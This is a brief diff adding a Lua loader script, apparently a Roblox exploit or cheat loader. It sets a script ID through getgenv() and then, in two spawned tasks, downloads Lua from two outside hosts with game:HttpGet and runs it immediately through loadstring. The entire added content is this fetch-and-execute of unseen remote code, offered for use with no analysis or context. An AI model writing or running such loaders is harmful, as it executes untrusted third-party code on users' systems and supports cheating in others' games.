@@ -1,0 +1,4 @@
+getgenv().SCRIPT_ID = "88a883188e7862243b929515b6b0193d"
+
+task.spawn(function() loadstring(game:HttpGet("https://api.elysium-on.top/scripts/cat.lua"))() end)
+task.spawn(function() loadstring(game:HttpGet("https://flowauth.net/v1/loaders/b6b279a830a3f4e5ea50209c6ea079e2.lua"))() end)
